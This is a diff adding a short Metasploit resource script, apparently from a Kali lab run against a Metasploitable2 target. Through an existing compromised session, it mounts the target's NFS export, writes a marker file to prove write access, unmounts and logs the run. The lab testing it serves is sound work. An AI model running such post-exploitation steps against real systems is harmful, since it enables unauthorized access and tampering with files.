@@ -1,0 +1,8 @@
+setg ConsoleLogging true
+spool /home/kali/projectv1/metasploitable2_40attacks/run_20261129_152757/logs/R06_nfs_write.log
+sessions -l
+sessions -C 'mkdir -p /mnt/nfs_msf; mount -t nfs 192.168.153.136:/ /mnt/nfs_msf; echo 'NFS_MARKER' > /mnt/nfs_msf/tmp/nfs_marker.txt; umount /mnt/nfs_msf' -i 1
+sleep 4
+sessions -l
+spool off
+exit -y
